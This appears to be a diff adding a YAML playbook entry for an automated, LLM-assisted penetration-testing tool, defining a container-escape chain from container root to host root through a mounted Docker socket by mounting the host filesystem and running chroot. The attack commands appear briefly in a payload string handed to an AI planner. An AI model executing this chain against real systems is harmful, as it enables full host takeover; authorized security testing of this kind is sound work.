@@ -1,0 +1,31 @@
+id: chain-container-escape
+match:
+  goal_type: exploit
+  asset_type: [container]
+  prior_state:
+    - target-authorization-confirmed
+    - container-root
+    - docker-socket-mounted
+notes: "Full chain from container root to host root via Docker socket. Mount host filesystem → chroot escape."
+steps:
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        echo "Chain: docker-socket → mount → chroot"
+        echo "Step 1: Verify Docker socket access at /var/run/docker.sock"
+    needs_llm: false
+    timeout_seconds: 10
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'From container with Docker socket, enumerate host containers, mount host filesystem to /mnt/host, chroot for host root shell.'
+      payload: 'Chain steps: (1) Verify socket, (2) docker run -v /:/mnt/host, (3) chroot /mnt/host'
+      inverse: 'Stop escape containers, remove mounted volumes, clean up images created during escape'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 5
+entry: code-exec
+produces: [host-root]
+reversible: false
+preconditions: [target-authorization-confirmed, container-root, docker-socket-mounted]
